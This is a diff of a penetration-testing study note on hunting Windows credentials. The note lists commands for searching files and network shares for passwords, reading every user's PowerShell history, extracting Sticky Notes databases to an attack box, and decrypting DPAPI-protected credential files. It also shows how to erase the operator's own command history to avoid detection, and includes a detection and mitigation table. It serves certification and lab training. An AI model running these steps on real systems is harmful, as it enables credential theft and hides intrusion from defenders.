@@ -1,148 +1,167 @@
-```markdown
----
-tags:
-  - cpts
-  - penetration-testing
-  - advanced-credential-hunting
-date: "2023-10-18"
-status: complete
-difficulty: intermediate
+
+
 ---
 
-# Advanced Credential Hunting
+`
 
-> **🎯 Objective:** Identify and extract credentials from unexpected locations in a Windows environment.
+# Credential Hunting
+
+> **🎯 Objective:** Locate stored credentials (plaintext, encoded, or DPAPI-encrypted) on a compromised Windows system or network shares to gain local admin access, an Active Directory foothold, or domain privilege escalation.
 
 ---
 
 ## 📋 Overview
 
-Advanced file system searching reveals credentials stored in non-standard locations such as StickyNotes databases, network share drives, system backup files, and application-specific storage. This involves manual search techniques complemented by automated enumeration tools.
+Credentials are the keys to the kingdom. Sysadmins and users frequently violate best practices by leaving passwords in configuration files, history logs, automated deployment scripts, or even desktop Sticky Notes. In Active Directory environments, loose permissions on network shares often expose sensitive files to all Domain Users.
 
-**Key Concepts:**
-- Advanced File System Searching
-- Manual Search Techniques
-- Automated Enumeration Tools
-- SQLite Database Analysis
+**Key Hunting Vectors:**
+1. Application Configuration Files (Cleartext in `.xml`, `.config`, etc.)
+2. Browser Dictionary Files (Accidental password saves in Chrome)
+3. Unattended Installation Files (`unattend.xml` auto-logon credentials)
+4. PowerShell History & Encrypted Credentials (DPAPI-protected `.xml` files)
+5. Network Shares & User Directories (Loose ACLs exposing `.kdbx`, `.rdp`, `.ppk`, Office docs)
+6. Windows Sticky Notes Database (`plum.sqlite`)
 
 ---
 
 ## 🔍 Phase 1: Discovery & Enumeration
 
-### Initial Reconnaissance
-```bash
-# Basic string searches for password strings in files
-cd c:\Users\htb-student\Documents & findstr /SI /M "password" *.xml *.ini *.txt
+### Automated Enumeration
+```powershell
+# Standard Windows enumeration tools with credential hunting capabilities
+.\winPEASany.exe quiet cmd
+.\SharpUp.exe audit
 
-# PowerShell string search
-select-string -Path C:\Users\htb-student\Documents\*.txt -Pattern password
-
-# Search with case-insensitive pattern
-findstr /si password *.xml *.ini *.txt *.config
-
-# Recursive file extension search
-Get-ChildItem C:\ -Recurse -Include *.rdp, *.config, *.vnc, *.cred -ErrorAction Ignore
+# Network Share Credential Hunting (Run from a domain-joined machine)
+.\Snaffler.exe -s -d domain.local -o snaffler_output.txt
 ```
 
-### Service-Specific Enumeration
-```bash
-# Search for specific file extensions
-dir /S /B *pass*.txt == *pass*.xml == *pass*.ini == *cred* == *vnc* == *.config*
+### Manual Enumeration Commands
 
-# Find config files system-wide
-where /R C:\ *.config
+**1. Search File Contents for Strings (CMD)**
+```cmd
+# Search recursively, case-insensitive, print only filenames with matches
+findstr /SIM /C:"password" *.xml *.ini *.txt *.config
 
-# Common high-value extensions:
-*.kdbx, *.vmdk, *.vdhx, *.ppk, *.rdp, *.vnc, *.cred, *.config
+# Search recursively, print line numbers (n), skip non-printable (p)
+findstr /spin "password" *.*
 ```
 
-### High-Value Targets to Search For
+**2. Search File Contents for Strings (PowerShell)**
+```powershell
+# Search specific directory for a pattern
+Select-String -Path C:\Users\*\Documents\*.txt -Pattern "password" -CaseSensitive:$false
+```
 
-| File/Artifact | Why It Matters |
-|---|---|
-| `plum.sqlite` / `plum.sqlite-shm` / `plum.sqlite-wal` | StickyNotes database with plaintext credentials |
-| `pagefile.sys` | Virtual memory file containing sensitive data |
-| `NetSetup.log` | Network setup logs with potential passwords |
-| `sam`, `system`, `software`, `security` | System registry backup files with stored credentials |
+**3. Search for Sensitive File Extensions (CMD)**
+```cmd
+# Recursively search C:\ for specific extensions
+where /R C:\ *.config *.rdp *.vnc *.cred
+```
 
-> [!TIP] Keyword Search Strategy
-> Always grep for these keywords in downloaded files:
-> ```text
-> password | passwd | pwd | secret | token | key | credential
-> conn | connect | auth | login | admin | root | backup
-> ```
+**4. Search for Sensitive File Extensions (PowerShell)**
+```powershell
+# Recursively search, ignoring access denied errors
+Get-ChildItem -Path C:\ -Recurse -Include *.rdp, *.config, *.vnc, *.cred, *.kdbx, *.ppk -ErrorAction SilentlyContinue
+```
+
+**5. Locate Sticky Notes Database**
+```powershell
+# Check for the Sticky Notes SQLite database and its write-ahead log files
+ls C:\Users\*\AppData\Local\Packages\Microsoft.MicrosoftStickyNotes_8wekyb3d8bbwe\LocalState\plum.sqlite*
+```
+
+**6. Other Files of Interest (Manual Check)**
+> [!INFO] Automated tools cover many of these, but manual verification is crucial.
+- `%SYSTEMDRIVE%\pagefile.sys` (May contain cleartext memory dumps)
+- `%WINDIR%\debug\NetSetup.log`
+- `%WINDIR%\repair\sam`, `system`, `software`, `security`
+- `%WINDIR%\System32\config\AppEvent.Evt`, `SecEvent.Evt`
+- `%WINDIR%\System32\CCM\logs\*.log` (SCCM logs)
+- `%USERPROFILE%\ntuser.dat`
+- `C:\ProgramData\Configs\*`
 
 ---
 
-## 💥 Phase 2: Vulnerability Identification
+## 💥 Phase 2: Exploitation
 
-### Common Findings Matrix
+### Attack Vector 1: Network Share Harvesting
+*If domain user folders have loose permissions (e.g., "Domain Users" have Read access to `\\FILE01\Users\*`).*
+```powershell
+# 1. Mount or browse the share
+dir \\FILE01\Users\
 
-| Finding | Impact | Severity |
-|---|---|---|
-| StickyNotes database with plaintext credentials | Compromises user accounts and sensitive information | High |
-| System registry backup files with stored credentials | Provides access to system-level privileges | Critical |
-| Network share drives containing sensitive documents | Exposes confidential data to unauthorized users | Medium |
+# 2. Search for high-value extensions across all user folders
+Get-ChildItem -Path \\FILE01\Users\ -Recurse -Include *.kdbx, *.vmdk, *.ppk, *.rdp, *password*.txt -ErrorAction SilentlyContinue
 
-### Misconfiguration Checklist
-- [ ] Unsecured network shares
-- [ ] Inadequate file permissions on critical directories
-- [ ] Lack of monitoring for SQLite database queries
+# 3. Download and crack/use found artifacts (e.g., KeePass .kdbx, SSH .ppk keys)
+```
 
----
+### Attack Vector 2: PowerShell History & Config Files
+*If cleartext credentials are found in history or configs.*
+```powershell
+# Read ALL accessible users' history files (Run as Admin for full access)
+foreach($user in ((ls C:\users).fullname)) {
+    cat "$user\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadline\ConsoleHost_history.txt" -ErrorAction SilentlyContinue
+}
+```
 
-## ⚔️ Phase 3: Exploitation
+### Attack Vector 3: Windows Sticky Notes Extraction
+*Users often save passwords in Sticky Notes, unaware it's a queryable SQLite database.*
 
-### Attack Vector 1: StickyNotes Database Analysis
-```bash
-# PowerShell SQLite query
-Set-ExecutionPolicy Bypass -Scope Process
-cd .\PSSQLite\
+**Method A: Local PowerShell (Requires PSSQLite module)**
+```powershell
+# 1. Bypass execution policy for the session
+Set-ExecutionPolicy Bypass -Scope Process -Force
+
+# 2. Import the module (ensure PSSQLite is in your path)
 Import-Module .\PSSQLite.psd1
 
-$db = 'C:\Users\<user>\AppData\Local\Packages\Microsoft.MicrosoftStickyNotes_8wekyb3d8bbwe\LocalState\plum.sqlite'
-Invoke-SqliteQuery -Database $db -Query "SELECT Text FROM Note" | ft -wrap
+# 3. Define the database path
+$db = 'C:\Users\htb-student\AppData\Local\Packages\Microsoft.MicrosoftStickyNotes_8wekyb3d8bbwe\LocalState\plum.sqlite'
+
+# 4. Query the Note table for plaintext content
+Invoke-SqliteQuery -Database $db -Query "SELECT Text FROM Note;" | Format-Table -Wrap
 ```
 
-### Attack Vector 2: System Backup File Analysis
+**Method B: Exfiltration to Attack Box (Recommended)**
 ```bash
-# Search for system backup files
-dir /S /B %WINDIR%\repair\sam == %WINDIR%\repair\system == %WINDIR%\repair\software
+# 1. Download ALL three related files (critical for SQLite integrity)
+# plum.sqlite, plum.sqlite-shm, plum.sqlite-wal
 
-# Extract strings from binary files
-strings.exe <binary_file> | findstr /i password
+# 2. Option 1: Open in "DB Browser for SQLite" and run:
+# SELECT Text FROM Note;
+
+# 3. Option 2: Use Linux 'strings' command for quick plaintext extraction
+strings plum.sqlite-wal | grep -i "password\|admin\|root\|vcenter"
 ```
 
-### Attack Vector 3: Network Share Drive Hunting
-```bash
-# Common network share credential hunting:
-net view \\<server>
-dir \\<server>\users\*
-dir \\<server>\shared\*
+### Attack Vector 4: PowerShell Encrypted Credentials (DPAPI)
+*If a `.xml` credential file is found. DPAPI ensures it can only be decrypted by the **same user** on the **same computer**.*
+```powershell
+# 1. Ensure you are executing this in the context of the user who created the file
+# 2. Import and decrypt the credential object
+$credential = Import-Clixml -Path 'C:\scripts\pass.xml'
 
-# Tools for automated share hunting:
-Snaffler.exe -s <domain-controller> -d <domain>
+# 3. Extract plaintext username and password
+$credential.GetNetworkCredential().username
+$credential.GetNetworkCredential().password
 ```
 
 ---
 
-## 🧠 Phase 4: Post-Exploitation
+## 🧠 Phase 3: Post-Exploitation & Cleanup
 
-### Privilege Escalation Paths
-```bash
-# Query system registry backup files
-reg query HKLM /f password /t REG_SZ /s
-reg query HKCU /f password /t REG_SZ /s
-```
+Credential hunting is primarily a **read-only** activity, making it inherently stealthy. However, proper operational security must be maintained.
 
-### Persistence & Lateral Movement
-```bash
-# Copy SQLite files to attack box and use strings
-strings plum.sqlite-wal | grep -i password
-strings plum.sqlite | grep -i root
+### Cleanup & Operational Security
+```powershell
+# 1. DO NOT delete the files you found (destroys evidence and alerts defenders).
+# 2. If you downloaded modules (like PSSQLite) to the target, remove them:
+Remove-Item -Path .\PSSQLite\ -Recurse -Force
 
-# Use DB Browser for SQLite
-# Query: SELECT Text FROM Note;
+# 3. Clear your own PowerShell history to avoid leaving traces of your enumeration:
+Remove-Item (Get-PSReadLineOption).HistorySavePath -ErrorAction SilentlyContinue
 ```
 
 ---
@@ -150,52 +169,56 @@ strings plum.sqlite | grep -i root
 ## 🗺️ Exam Mental Model
 
 ```text
-Advanced Credential Hunting
-├── Manual File System Searches
-│   ├── Basic String Searches
-│   └── PowerShell Search Methods
-├── StickyNotes Database Analysis
-└── Network Share Drive Hunting
+Credential Hunting
+ ├── Config/History     ➔ findstr / Select-String for "password" in .xml, .txt, ConsoleHost_history.txt
+ ├── Unattend.xml       ➔ Search C:\Windows\Panther\ ➔ Check for AutoLogon / Base64
+ ├── Network Shares     ➔ Snaffler or Get-ChildItem for .kdbx, .ppk, .rdp, *password*.txt
+ ├── Sticky Notes       ➔ Copy plum.sqlite + .shm + .wal ➔ Query "SELECT Text FROM Note;" or use `strings`
+ ├── PS Clixml (DPAPI)  ➔ Import-Clixml ➔ .GetNetworkCredential().Password (Must be same user!)
+ └── Other Files        ➔ pagefile.sys, NetSetup.log, CCM\logs, ntuser.dat
 ```
-
-> [!SUCCESS] Advanced Credential Hunting Rule of Thumb
-> Always check unexpected locations for credentials, such as StickyNotes databases and system backup files.
 
 ---
 
 ## 🛡️ Defensive Perspective
 
-| Attack | Detection | Mitigation |
+| Attack Vector | Detection (Windows Event Logs) | Mitigation |
 |---|---|---|
-| SQLite database queries on StickyNotes files | Monitor access to plum.sqlite files | Secure storage of SQLite databases |
-| Registry searches for credential patterns | Implement file integrity monitoring | Regular cleanup of backup files |
-| Network share enumeration activities | Review network share permissions | User education on secure password storage |
+| Network Share Exposure | Event ID 4663 (File access on share), 5140 (Share access) | Enforce strict NTFS/share permissions; disable "Domain Users" read access to personal folders. |
+| Sticky Notes DB Access | Event ID 4663 (Access to `plum.sqlite` or `LocalState` folder) | User education; AppLocker/WDAC to restrict unauthorized SQLite viewers. |
+| Config/History Files | Event ID 4663 (Access to sensitive directories like `C:\scripts\`) | Never store cleartext passwords in scripts; disable PSReadLine history logging via GPO. |
+| DPAPI / Clixml Abuse | Event ID 4688 (Execution of scripts accessing `.xml` files) | Use Managed Service Accounts (gMSA) or Windows Credential Manager instead of exported Clixml files. |
 
 ---
 
 ## 📚 Key Takeaways
 
 > [!ABSTRACT] Must Remember
-> 1. **StickyNotes databases** often contain plaintext credentials.
-> 2. **System backup files** may contain registry copies with credentials.
-> 3. **Network shares** frequently store sensitive documents.
-> 4. **Manual searching** complements automated enumeration tools.
-> 5. **Multiple file types** should be examined systematically.
-> 6. **PowerShell provides powerful** search capabilities for credential hunting.
+> 1. **Re-enumerate Post-Escalation**: Always re-check PowerShell history and config files for *all* users after gaining Local Admin. Previously "Access Denied" files are now readable.
+> 2. **Sticky Notes are a Goldmine**: Always copy `plum.sqlite`, `.shm`, and `.wal` together. The `.wal` (Write-Ahead Log) often contains the most recent, uncommitted plaintext notes.
+> 3. **`strings` is your friend**: When exfiltrating databases or log files to your attack box, `strings <file> | grep -i "pass"` is a fast, low-effort way to find plaintext secrets without setting up a SQLite viewer.
+> 4. **Don't Blindly Trust Tools**: Automated scripts miss custom file names or unusual directories. Knowing manual `findstr`, `Select-String`, and `Get-ChildItem` syntax is mandatory for HTB and real-world engagements.
 
 ---
 
 ## 🔗 Related Topics
-
-- [[manual-reconnaissance]]
-- [[system-backup-analysis]]
-- [[network-share-exploitation]]
+- [[Windows DPAPI Internals]]
+- [[Active Directory Credential Dumping (NTDS.dit, LSASS)]]
+- [[Network Share Enumeration & Snaffler]]
+- [[PowerShell Security & Constrained Language Mode]]
 
 ---
 
 ## 🧪 Practice
-
-- [ ] HTB Room: `ACADEMY-WINLPE-WS01`
-- [ ] CTF Challenge: `StickyNotes Database Analysis`
-- [ ] Reproduce exploit manually without tools
+- [ ] Spawn a Windows HTB machine and manually locate the `ConsoleHost_history.txt` file for multiple users.
+- [ ] Create a dummy Sticky Note with a fake password, locate the `plum.sqlite` files, and extract the text using the `strings` command on your attack box.
+- [ ] Practice the `Get-ChildItem` recursive search for `.rdp` and `.config` files, ensuring you use `-ErrorAction SilentlyContinue` to avoid permission spam.
+- [ ] Create a dummy credential file (`Get-Credential | Export-Clixml -Path C:\temp\test.xml`), then practice decrypting it using `.GetNetworkCredential()`.
 ```
+
+### Key Additions Based on New Lecture:
+1. **Network Shares & Snaffler**: Added explicit commands for hunting loose permissions on network drives, targeting high-value extensions (`.kdbx`, `.ppk`, `.rdp`).
+2. **Refined Search Commands**: Cleaned up the lecture's `findstr` and `Get-ChildItem` examples into reliable, copy-pasteable formats with clear flag explanations.
+3. **Sticky Notes Deep Dive**: Added a dedicated exploitation vector for `plum.sqlite`, including the critical detail that you must download the `.sqlite`, `.shm`, and `.wal` files together, plus both PowerShell and Linux `strings` extraction methods.
+4. **Other Files of Interest**: Consolidated the lecture's list of obscure but valuable files (`pagefile.sys`, `NetSetup.log`, `CCM\logs`, etc.) into a clean, scannable reference block.
+5. **Mental Model & Takeaways**: Updated to reflect the new vectors, emphasizing the `strings` utility and the danger of blind reliance on automated enumeration tools.
